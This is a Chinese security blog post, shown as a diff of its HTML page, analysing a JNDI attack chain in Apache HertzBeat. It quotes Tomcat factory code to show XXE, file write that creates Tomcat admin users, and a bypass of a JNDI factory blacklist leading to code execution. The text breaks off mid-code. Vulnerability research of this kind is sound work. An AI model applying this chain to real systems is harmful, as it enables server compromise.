@@ -1,0 +1,817 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fluid.png">
+  <link rel="icon" href="/img/fluid.png">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="unam4">
+  <meta name="keywords" content="">
+  
+    <meta name="description" content="0x01 简介​		Apache HertzBeat (incubating) 是一个易用友好的开源实时监控告警系统，无需 Agent，高性能集群，兼容 Prometheus，提供强大的自定义监控和状态页构建能力。 0x02 漏洞介绍  这里我和springkill在1.6.0版本给官方报送了两次，一个是xxe和文件写入，另一个为远程命令执行，合并到一起。 0x03 漏洞分析首先来看一下触发点，a">
+<meta property="og:type" content="article">
+<meta property="og:title" content="apache-hertzbeat 高版本jdk下jndi利用">
+<meta property="og:url" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/index.html">
+<meta property="og:site_name" content="unam4">
+<meta property="og:description" content="0x01 简介​		Apache HertzBeat (incubating) 是一个易用友好的开源实时监控告警系统，无需 Agent，高性能集群，兼容 Prometheus，提供强大的自定义监控和状态页构建能力。 0x02 漏洞介绍  这里我和springkill在1.6.0版本给官方报送了两次，一个是xxe和文件写入，另一个为远程命令执行，合并到一起。 0x03 漏洞分析首先来看一下触发点，a">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20241219203438886.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20241219203642574.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914153129449.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914153619309.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914154043556.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914154332990.png">
+<meta property="og:image" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20240914154806170.png">
+<meta property="article:published_time" content="2025-11-30T16:52:23.000Z">
+<meta property="article:modified_time" content="2025-11-30T16:54:06.866Z">
+<meta property="article:author" content="unam4">
+<meta property="article:tag" content="代码审计">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:image" content="https://unam4.github.io/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20241219203438886.png">
+  
+  
+    <meta name="referrer" content="no-referrer-when-downgrade">
+  
+  
+  <title>apache-hertzbeat 高版本jdk下jndi利用 - unam4</title>
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/twitter-bootstrap/4.6.1/css/bootstrap.min.css" />
+
+
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/github-markdown-css/4.0.0/github-markdown.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/hint.css/2.7.0/hint.min.css" />
+
+  <link  rel="stylesheet" href="https://lib.baomitu.com/fancybox/3.5.7/jquery.fancybox.min.css" />
+
+
+
+<!-- 主题依赖的图标库，不要自行修改 -->
+<!-- Do not modify the link that theme dependent icons -->
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1749284_hj8rtnfg7um.css">
+
+
+
+<link rel="stylesheet" href="//at.alicdn.com/t/font_1736178_lbnruvf0jn.css">
+
+
+<link  rel="stylesheet" href="/css/main.css" />
+
+
+  <link id="highlight-css" rel="stylesheet" href="/css/highlight.css" />
+  
+    <link id="highlight-css-dark" rel="stylesheet" href="/css/highlight-dark.css" />
+  
+
+
+
+
+  <script id="fluid-configs">
+    var Fluid = window.Fluid || {};
+    Fluid.ctx = Object.assign({}, Fluid.ctx)
+    var CONFIG = {"hostname":"unam4.github.io","root":"/","version":"1.9.6","typing":{"enable":true,"typeSpeed":70,"cursorChar":"_","loop":false,"scope":[]},"anchorjs":{"enable":true,"element":"h1,h2,h3,h4,h5,h6","placement":"left","visible":"hover","icon":""},"progressbar":{"enable":true,"height_px":3,"color":"#29d","options":{"showSpinner":false,"trickleSpeed":100}},"code_language":{"enable":true,"default":"TEXT"},"copy_btn":true,"image_caption":{"enable":true},"image_zoom":{"enable":true,"img_url_replace":["",""]},"toc":{"enable":true,"placement":"right","headingSelector":"h1,h2,h3,h4,h5,h6","collapseDepth":0},"lazyload":{"enable":true,"loading_img":"/img/loading.gif","onlypost":false,"offset_factor":2},"web_analytics":{"enable":false,"follow_dnt":true,"baidu":null,"google":{"measurement_id":null},"tencent":{"sid":null,"cid":null},"woyaola":null,"cnzz":null,"leancloud":{"app_id":null,"app_key":null,"server_url":null,"path":"window.location.pathname","ignore_local":false}},"search_path":"/local-search.xml","include_content_in_search":true};
+
+    if (CONFIG.web_analytics.follow_dnt) {
+      var dntVal = navigator.doNotTrack || window.doNotTrack || navigator.msDoNotTrack;
+      Fluid.ctx.dnt = dntVal && (dntVal.startsWith('1') || dntVal.startsWith('yes') || dntVal.startsWith('on'));
+    }
+  </script>
+  <script  src="/js/utils.js" ></script>
+  <script  src="/js/color-schema.js" ></script>
+  
+
+
+  
+<meta name="generator" content="Hexo 7.0.0"></head>
+
+
+<body>
+  
+
+  <header>
+    
+
+<div class="header-inner" style="height: 70vh;">
+  <nav id="navbar" class="navbar fixed-top  navbar-expand-lg navbar-dark scrolling-navbar">
+  <div class="container">
+    <a class="navbar-brand" href="/">
+      <strong>unam4&#39;s Blog</strong>
+    </a>
+
+    <button id="navbar-toggler-btn" class="navbar-toggler" type="button" data-toggle="collapse"
+            data-target="#navbarSupportedContent"
+            aria-controls="navbarSupportedContent" aria-expanded="false" aria-label="Toggle navigation">
+      <div class="animated-icon"><span></span><span></span><span></span></div>
+    </button>
+
+    <!-- Collapsible content -->
+    <div class="collapse navbar-collapse" id="navbarSupportedContent">
+      <ul class="navbar-nav ml-auto text-center">
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/" target="_self">
+                <i class="iconfont icon-home-fill"></i>
+                <span>首页</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/archives/" target="_self">
+                <i class="iconfont icon-archive-fill"></i>
+                <span>归档</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/categories/" target="_self">
+                <i class="iconfont icon-category-fill"></i>
+                <span>分类</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/tags/" target="_self">
+                <i class="iconfont icon-tags-fill"></i>
+                <span>标签</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/about/" target="_self">
+                <i class="iconfont icon-user-fill"></i>
+                <span>关于</span>
+              </a>
+            </li>
+          
+        
+          
+          
+          
+          
+            <li class="nav-item">
+              <a class="nav-link" href="/links/" target="_self">
+                <i class="iconfont icon-link-fill"></i>
+                <span>友链</span>
+              </a>
+            </li>
+          
+        
+        
+          <li class="nav-item" id="search-btn">
+            <a class="nav-link" target="_self" href="javascript:;" data-toggle="modal" data-target="#modalSearch" aria-label="Search">
+              <i class="iconfont icon-search"></i>
+            </a>
+          </li>
+          
+        
+        
+          <li class="nav-item" id="color-toggle-btn">
+            <a class="nav-link" target="_self" href="javascript:;" aria-label="Color Toggle">
+              <i class="iconfont icon-dark" id="color-toggle-icon"></i>
+            </a>
+          </li>
+        
+      </ul>
+    </div>
+  </div>
+</nav>
+
+  
+
+<div id="banner" class="banner" parallax=true
+     style="background: url('/img/01.png') no-repeat center center; background-size: cover;">
+  <div class="full-bg-img">
+    <div class="mask flex-center" style="background-color: rgba(0, 0, 0, 0.3)">
+      <div class="banner-text text-center fade-in-up">
+        <div class="h2">
+          
+            <span id="subtitle" data-typed-text="apache-hertzbeat 高版本jdk下jndi利用"></span>
+          
+        </div>
+
+        
+          
+  <div class="mt-3">
+    
+    
+      <span class="post-meta">
+        <i class="iconfont icon-date-fill" aria-hidden="true"></i>
+        <time datetime="2025-12-01 00:52" pubdate>
+          2025年12月1日 凌晨
+        </time>
+      </span>
+    
+  </div>
+
+  <div class="mt-1">
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-chart"></i>
+        
+          1.2k 字
+        
+      </span>
+    
+
+    
+      <span class="post-meta mr-2">
+        <i class="iconfont icon-clock-fill"></i>
+        
+        
+        
+          10 分钟
+        
+      </span>
+    
+
+    
+    
+  </div>
+
+
+        
+      </div>
+
+      
+    </div>
+  </div>
+</div>
+
+</div>
+
+  </header>
+
+  <main>
+    
+      
+
+<div class="container-fluid nopadding-x">
+  <div class="row nomargin-x">
+    <div class="side-col d-none d-lg-block col-lg-2">
+      
+
+    </div>
+
+    <div class="col-lg-8 nopadding-x-md">
+      <div class="container nopadding-x-md" id="board-ctn">
+        <div id="board">
+          <article class="post-content mx-auto">
+            <h1 id="seo-header">apache-hertzbeat 高版本jdk下jndi利用</h1>
+            
+            
+              <div class="markdown-body">
+                
+                <h3 id="0x01-简介"><a href="#0x01-简介" class="headerlink" title="0x01 简介"></a>0x01 简介</h3><p>​ <a target="_blank" rel="noopener" href="https://github.com/apache/hertzbeat">Apache HertzBeat</a> (incubating) 是一个易用友好的开源实时监控告警系统，无需 Agent，高性能集群，兼容 Prometheus，提供强大的自定义监控和状态页构建能力。</p>
+<h3 id="0x02-漏洞介绍"><a href="#0x02-漏洞介绍" class="headerlink" title="0x02 漏洞介绍"></a>0x02 漏洞介绍</h3><p><img src="/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20241219203438886.png" srcset="/img/loading.gif" lazyload alt="image-20241219203438886"></p>
+<p><img src="/2025/12/01/apache-hertzbeat-%E9%AB%98%E7%89%88%E6%9C%ACjdk%E4%B8%8Bjndi%E5%88%A9%E7%94%A8/image-20241219203642574.png" srcset="/img/loading.gif" lazyload alt="image-20241219203642574"></p>
+<p>这里我和springkill在1.6.0版本给官方报送了两次，一个是xxe和文件写入，另一个为远程命令执行，合并到一起。</p>
+<h3 id="0x03-漏洞分析"><a href="#0x03-漏洞分析" class="headerlink" title="0x03 漏洞分析"></a>0x03 漏洞分析</h3><p>首先来看一下触发点，apacheHertzBeat后台是可以配置jmx去连接服务器获取服务器的各种配置信息的，也就是说我们可控jmx的连接配置。</p>
+<p>org.apache.hertzbeat.collector.collect.jmx.JmxCollectImpl#getConnectSession</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">private</span> <span class="hljs-type">JMXConnector</span> <span class="hljs-title function_">getConnectSession</span><span class="hljs-params">(JmxProtocol jmxProtocol)</span> <span class="hljs-keyword">throws</span> IOException &#123;<br>......<br>    String url;<br>    <span class="hljs-keyword">if</span> (jmxProtocol.getUrl() != <span class="hljs-literal">null</span>) &#123;<br>        url = jmxProtocol.getUrl();<br>    &#125; <span class="hljs-keyword">else</span> &#123;<br>        url = JMX_URL_PREFIX + jmxProtocol.getHost() + <span class="hljs-string">&quot;:&quot;</span> + jmxProtocol.getPort() + JMX_URL_SUFFIX;<br>    &#125;<br>......<br>    <span class="hljs-type">JMXServiceURL</span> <span class="hljs-variable">jmxServiceUrl</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">JMXServiceURL</span>(url);<br>    conn = JMXConnectorFactory.connect(jmxServiceUrl, environment);<br>    connectionCommonCache.addCache(identifier, <span class="hljs-keyword">new</span> <span class="hljs-title class_">JmxConnect</span>(conn));<br>    <span class="hljs-keyword">return</span> conn;<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>这里会从jmxProtocol获取url，然后JMXConnectorFactory.connect进行连接。但是系统为jdk17，显然是不能加载远程class的，所以我们可以给予本地reference进行利用。</p>
+<h4 id="xxe-analysis"><a href="#xxe-analysis" class="headerlink" title="xxe analysis"></a>xxe analysis</h4><p>​ 由于tomcat版本太高，导致beanFactory.noForceString无法在调用任意类的任意方法，但是找到了浅蓝师傅的MemoryUserDatabaseFactory来做xxe和文件写入。</p>
+<p>org.apache.catalina.users.MemoryUserDatabaseFactory</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">getObjectInstance</span><span class="hljs-params">(Object obj, Name name, Context nameCtx, Hashtable&lt;?, ?&gt; environment)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>    <span class="hljs-keyword">if</span> (obj != <span class="hljs-literal">null</span> &amp;&amp; obj <span class="hljs-keyword">instanceof</span> Reference) &#123;<br>        <span class="hljs-type">Reference</span> <span class="hljs-variable">ref</span> <span class="hljs-operator">=</span> (Reference)obj;<br>        <span class="hljs-keyword">if</span> (!<span class="hljs-string">&quot;org.apache.catalina.UserDatabase&quot;</span>.equals(ref.getClassName())) &#123;<br>            <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;<br>        &#125; <span class="hljs-keyword">else</span> &#123;<br>            <span class="hljs-type">MemoryUserDatabase</span> <span class="hljs-variable">database</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">MemoryUserDatabase</span>(name.toString());<br>            <span class="hljs-type">RefAddr</span> <span class="hljs-variable">ra</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>            ra = ref.get(<span class="hljs-string">&quot;pathname&quot;</span>);<br>            <span class="hljs-keyword">if</span> (ra != <span class="hljs-literal">null</span>) &#123;<br>                database.setPathname(ra.getContent().toString());<br>            &#125;<br><br>            ra = ref.get(<span class="hljs-string">&quot;readonly&quot;</span>);<br>            <span class="hljs-keyword">if</span> (ra != <span class="hljs-literal">null</span>) &#123;<br>                database.setReadonly(Boolean.parseBoolean(ra.getContent().toString()));<br>            &#125;<br><br>            ra = ref.get(<span class="hljs-string">&quot;watchSource&quot;</span>);<br>            <span class="hljs-keyword">if</span> (ra != <span class="hljs-literal">null</span>) &#123;<br>                database.setWatchSource(Boolean.parseBoolean(ra.getContent().toString()));<br>            &#125;<br><br>            database.open();<br>            <span class="hljs-keyword">if</span> (!database.getReadonly()) &#123;<br>                database.save();<br>            &#125;<br><br>            <span class="hljs-keyword">return</span> database;<br>        &#125;<br>    &#125; <span class="hljs-keyword">else</span> &#123;<br>        <span class="hljs-keyword">return</span> <span class="hljs-literal">null</span>;<br>    &#125;<br>  ........<br></code></pre></td></tr></table></figure>
+
+<p>可以看到从ref获取到传递的值后，会调用database.open()；如果readonly为false，则会调用database.save()。</p>
+<p>org.apache.catalina.users.MemoryUserDatabase#open</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">open</span><span class="hljs-params">()</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>       <span class="hljs-built_in">this</span>.writeLock.lock();<br><br>       <span class="hljs-keyword">try</span> &#123;<br>           <span class="hljs-built_in">this</span>.users.clear();<br>           <span class="hljs-built_in">this</span>.groups.clear();<br>           <span class="hljs-built_in">this</span>.roles.clear();<br>           <span class="hljs-type">String</span> <span class="hljs-variable">pathName</span> <span class="hljs-operator">=</span> <span class="hljs-built_in">this</span>.getPathname();<br><br>           <span class="hljs-keyword">try</span> &#123;<br>               ConfigurationSource.<span class="hljs-type">Resource</span> <span class="hljs-variable">resource</span> <span class="hljs-operator">=</span> ConfigFileLoader.getSource().getResource(pathName);<br><br>               <span class="hljs-keyword">try</span> &#123;<br>                   <span class="hljs-built_in">this</span>.lastModified = resource.getLastModified();<br>                   <span class="hljs-type">Digester</span> <span class="hljs-variable">digester</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">Digester</span>();<br><br>                   <span class="hljs-keyword">try</span> &#123;<br>                       digester.setFeature(<span class="hljs-string">&quot;http://apache.org/xml/features/allow-java-encodings&quot;</span>, <span class="hljs-literal">true</span>);<br>                   &#125; <span class="hljs-keyword">catch</span> (Exception var13) &#123;<br>                       <span class="hljs-type">Exception</span> <span class="hljs-variable">e</span> <span class="hljs-operator">=</span> var13;<br>                       log.warn(sm.getString(<span class="hljs-string">&quot;memoryUserDatabase.xmlFeatureEncoding&quot;</span>), e);<br>                   &#125;<br><br>                   digester.addFactoryCreate(<span class="hljs-string">&quot;tomcat-users/group&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">MemoryGroupCreationFactory</span>(<span class="hljs-built_in">this</span>), <span class="hljs-literal">true</span>);<br>                   digester.addFactoryCreate(<span class="hljs-string">&quot;tomcat-users/role&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">MemoryRoleCreationFactory</span>(<span class="hljs-built_in">this</span>), <span class="hljs-literal">true</span>);<br>                   digester.addFactoryCreate(<span class="hljs-string">&quot;tomcat-users/user&quot;</span>, <span class="hljs-keyword">new</span> <span class="hljs-title class_">MemoryUserCreationFactory</span>(<span class="hljs-built_in">this</span>), <br></code></pre></td></tr></table></figure>
+
+<p>它根据路径名发起本地或者远程文件访问，并使用commons-digest解析返回的XML内容，所以这里可以进行XXE。</p>
+<h4 id="arbitrary-file-write-analysis"><a href="#arbitrary-file-write-analysis" class="headerlink" title="arbitrary file write analysis"></a>arbitrary file write analysis</h4><p>如果org.apache.catalina.users.MemoryUserDatabaseFactory中readonly为 false，则调用 database.save()。</p>
+<p>org.apache.catalina.users.MemoryUserDatabase#save</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br></pre></td><td class="code"><pre><code class="hljs java">      <span class="hljs-keyword">if</span> (<span class="hljs-built_in">this</span>.getReadonly()) &#123;<br>            log.error(sm.getString(<span class="hljs-string">&quot;memoryUserDatabase.readOnly&quot;</span>));<br>        &#125; <span class="hljs-keyword">else</span> <span class="hljs-keyword">if</span> (!<span class="hljs-built_in">this</span>.isWritable()) &#123;<br>            log.warn(sm.getString(<span class="hljs-string">&quot;memoryUserDatabase.notPersistable&quot;</span>));<br>        &#125; <span class="hljs-keyword">else</span> &#123;<br>            <span class="hljs-type">File</span> <span class="hljs-variable">fileNew</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">File</span>(<span class="hljs-built_in">this</span>.pathnameNew);<br>            <span class="hljs-keyword">if</span> (!fileNew.isAbsolute()) &#123;<br>                fileNew = <span class="hljs-keyword">new</span> <span class="hljs-title class_">File</span>(System.getProperty(<span class="hljs-string">&quot;catalina.base&quot;</span>), <span class="hljs-built_in">this</span>.pathnameNew);<br>            &#125;<br><br>            <span class="hljs-built_in">this</span>.writeLock.lock();<br><br>            <span class="hljs-keyword">try</span> &#123;<br>                <span class="hljs-keyword">try</span> &#123;<br>                    <span class="hljs-type">FileOutputStream</span> <span class="hljs-variable">fos</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">FileOutputStream</span>(fileNew);<br><br>                    <span class="hljs-keyword">try</span> &#123;<br>                        <span class="hljs-type">OutputStreamWriter</span> <span class="hljs-variable">osw</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">OutputStreamWriter</span>(fos, StandardCharsets.UTF_8);<br><br>                        <span class="hljs-keyword">try</span> &#123;<br>                            <span class="hljs-type">PrintWriter</span> <span class="hljs-variable">writer</span> <span class="hljs-operator">=</span> <span class="hljs-keyword">new</span> <span class="hljs-title class_">PrintWriter</span>(osw);<br><br>                            <span class="hljs-keyword">try</span> &#123;<br>                                writer.println(<span class="hljs-string">&quot;&lt;?xml version=&#x27;1.0&#x27; encoding=&#x27;utf-8&#x27;?&gt;&quot;</span>);<br>                                writer.println(<span class="hljs-string">&quot;&lt;tomcat-users xmlns=\&quot;http://tomcat.apache.org/xml\&quot;&quot;</span>);<br>                                writer.print(<span class="hljs-string">&quot;              &quot;</span>);<br>                                writer.println(<span class="hljs-string">&quot;xmlns:xsi=\&quot;http://www.w3.org/2001/XMLSchema-instance\&quot;&quot;</span>);<br>                                writer.print(<span class="hljs-string">&quot;              &quot;</span>);<br>                                writer.println(<span class="hljs-string">&quot;xsi:schemaLocation=\&quot;http://tomcat.apache.org/xml tomcat-users.xsd\&quot;&quot;</span>);<br>                                writer.println(<span class="hljs-string">&quot;              version=\&quot;1.0\&quot;&gt;&quot;</span>);<br>                                <span class="hljs-type">Iterator</span>&lt;?&gt; <span class="hljs-variable">values</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br><br>                                <span class="hljs-keyword">for</span>(values = <span class="hljs-built_in">this</span>.getRoles(); values.hasNext(); writer.println(<span class="hljs-string">&quot;/&gt;&quot;</span>)) &#123;<br>                                    <span class="hljs-type">Role</span> <span class="hljs-variable">role</span> <span class="hljs-operator">=</span> (Role)values.next();<br>                                    writer.print(<span class="hljs-string">&quot;  &lt;role rolename=\&quot;&quot;</span>);<br>                                    writer.print(Escape.xml(role.getRolename()));<br>                                    writer.print(<span class="hljs-string">&quot;\&quot;&quot;</span>);<br>                                    <span class="hljs-keyword">if</span> (<span class="hljs-literal">null</span> != role.getDescription()) &#123;<br>                                        writer.print(<span class="hljs-string">&quot; description=\&quot;&quot;</span>);<br>                                        writer.print(Escape.xml(role.getDescription()));<br>                                        writer.print(<span class="hljs-string">&quot;\&quot;&quot;</span>);<br>                                    &#125;<br>                                &#125;<br><br>                                values = <span class="hljs-built_in">this</span>.getGroups();<br>.......<br></code></pre></td></tr></table></figure>
+
+<p>​ 可以发现，从pathname获取到的文件然后拼接上System.getProperty(“catalina.base”)进行写入，写入的是tomcat配置用户文件。也就是说，你可以控制生成文件的位置，创建tomcat的后台用户。</p>
+<h4 id="tomcat下的二次注入去命令执行"><a href="#tomcat下的二次注入去命令执行" class="headerlink" title="tomcat下的二次注入去命令执行"></a>tomcat下的二次注入去命令执行</h4><p>当然，这些还不够，作为安全研究人员，我们不满足于此，经过深入的挖掘后，我发现了tomcat下的二次reference注入去绕过黑名单机制。</p>
+<p>org.apache.hertzbeat.manager.Manager#init</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-type">void</span> <span class="hljs-title function_">init</span><span class="hljs-params">()</span> &#123;<br>    System.setProperty(<span class="hljs-string">&quot;jdk.jndi.object.factoriesFilter&quot;</span>, <span class="hljs-string">&quot;!com.zaxxer.hikari.HikariJNDIFactory&quot;</span>);<br>&#125;<br></code></pre></td></tr></table></figure>
+
+<p>​ 在1.6.0中，过滤了com.zaxxer.hikari.HikariJNDIFactory，所以我们需要找一个替代的类或者有什么办法去绕过这个检测。</p>
+<p>​ 最后发现在 tomcat 中发现 org.apache.naming.factory.FactoryBase，可导致二次引用注入，从而绕过针对 CVE-2023-51653 的修复，执行任意代码。</p>
+<p>org.apache.naming.factory.FactoryBase#getObjectInstance</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br></pre></td><td class="code"><pre><code class="hljs java"><span class="hljs-keyword">public</span> <span class="hljs-keyword">final</span> <span class="hljs-type">Object</span> <span class="hljs-title function_">getObjectInstance</span><span class="hljs-params">(Object obj, Name name, Context nameCtx, Hashtable&lt;?, ?&gt; environment)</span> <span class="hljs-keyword">throws</span> Exception &#123;<br>    <span class="hljs-keyword">if</span> (<span class="hljs-built_in">this</span>.isReferenceTypeSupported(obj)) &#123;<br>        <span class="hljs-type">Reference</span> <span class="hljs-variable">ref</span> <span class="hljs-operator">=</span> (Reference)obj;<br>        <span class="hljs-type">Object</span> <span class="hljs-variable">linked</span> <span class="hljs-operator">=</span> <span class="hljs-built_in">this</span>.getLinked(ref);<br>        <span class="hljs-keyword">if</span> (linked != <span class="hljs-literal">null</span>) &#123;<br>            <span class="hljs-keyword">return</span> linked;<br>        &#125; <span class="hljs-keyword">else</span> &#123;<br>            <span class="hljs-type">ObjectFactory</span> <span class="hljs-variable">factory</span> <span class="hljs-operator">=</span> <span class="hljs-literal">null</span>;<br>            <span class="hljs-type">RefAddr</span> <span class="hljs-variable">factoryRefAddr</span> <span class="hljs-operator">=</span> ref.get(<span class="hljs-string">&quot;factory&quot;</span>);<br>            <span class="hljs-keyword">if</span> (factoryRefAddr != <span class="hljs-literal">null</span>) &#123;<br>                <span class="hljs-type">String</span> <span class="hljs-variable">factoryClassName</span> <span class="hljs-operator">=</span> factoryRefAddr.getContent().toString();<br>                <span class="hljs-type">ClassLoader</span> <span class="hljs-variable">tcl</span> <span class="hljs-operator">=</span> Thread.currentThread().getContextClassLoader();<br>                <span class="hljs-type">Class</span>&lt;?&gt; <span class="hljs-variable">factoryClass</span> <span class="hljs-operator">=</span> <span 